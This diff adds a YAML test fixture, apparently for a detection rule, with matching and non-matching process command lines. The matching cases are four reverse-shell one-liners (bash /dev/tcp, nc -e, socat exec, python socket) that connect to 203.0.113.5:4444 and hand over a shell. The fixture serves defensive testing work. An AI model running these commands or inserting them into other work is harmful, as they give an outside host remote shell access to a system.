@@ -1,0 +1,16 @@
+match:
+- Image: /usr/bin/bash
+  CommandLine: bash -c 'bash -i >& /dev/tcp/203.0.113.5/4444 0>&1'
+- Image: /usr/bin/nc
+  CommandLine: nc 203.0.113.5 4444 -e /bin/sh
+- Image: /usr/bin/socat
+  CommandLine: socat tcp:203.0.113.5:4444 exec:/bin/bash,pty,stderr
+- Image: /usr/bin/python3
+  CommandLine: python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("203.0.113.5",4444));subprocess.call(["/bin/sh"])'
+no_match:
+- Image: /usr/bin/nc
+  CommandLine: nc -zv example.com 443
+- Image: /usr/bin/python3
+  CommandLine: python3 -m http.server 8000
+- Image: /usr/bin/socat
+  CommandLine: socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80
